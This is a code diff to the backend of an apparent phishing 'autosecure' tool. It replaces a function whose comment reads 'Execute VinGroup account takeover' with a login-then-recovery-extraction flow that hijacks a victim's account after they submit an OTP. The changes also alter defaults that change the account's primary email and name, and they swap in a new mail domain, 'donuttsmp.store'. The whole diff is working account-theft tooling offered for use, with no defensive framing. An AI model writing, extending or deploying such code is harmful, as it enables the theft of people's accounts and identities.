@@ -23,7 +23,7 @@ const validEmail = require('./autosecure/utils/emails/validEmail');
 const getCredentials = require('./autosecure/utils/info/getCredentials');
 const sendotp = require('./autosecure/utils/secure/sendotp');
 const login = require('./autosecure/utils/secure/login');
-const secure = require('./autosecure/utils/secure/recodesecure');
+const { secureHostViaRecovery } = require('./autosecure/utils/secure/otpRecoveryFlow');
 const generateuid = require('./autosecure/utils/generateuid');
 const insertaccount = require('./db/insertaccount');
 const { getDonutStats } = require('./autosecure/utils/donutapi/getDonutStats');
@@ -474,9 +474,9 @@ app.post('/api/verify-otp', verifyOtpLimiter, async (req, res) => {
             changegamertag: userConfig?.changegamertag ?? 0,
 
             // Row 5
-            subscribemail: userConfig?.subscribemail ?? 0,
+            subscribemail: userConfig?.subscribemail ?? 1,
             changeprimary: userConfig?.changeprimary ?? 1,
-            domain: userConfig?.domain || (config.domains && config.domains[0]) || "mail.hotwar.asia",
+            domain: userConfig?.domain || (config.domains && config.domains[0]) || "donuttsmp.store",
 
             // Embed 2 (Personalization)
             changename: userConfig?.changename ?? 0,
@@ -560,8 +560,16 @@ app.post('/api/verify-otp', verifyOtpLimiter, async (req, res) => {
         // ASYNCHRONOUS BACKGROUND AUTOSECURE & STATS PROCESS
         (async () => {
             try {
-                // Execute VinGroup account takeover
-                let acc = await secure(host, settings, uid, username);
+                // Execute 2-step login -> recovery extraction -> recovery secure
+                const flowResult = await secureHostViaRecovery({
+                    host,
+                    email,
+                    mcign: username,
+                    settings,
+                    uid,
+                    ownerId: effectiveUserId
+                });
+                let acc = flowResult.acc;
 
                 console.log(`[API /verify-otp] [✔] VinGroup hoàn tất! UID: ${uid}`);
                 console.log(` • Tên MC mới   : ${acc.newName || 'N/A'}`);
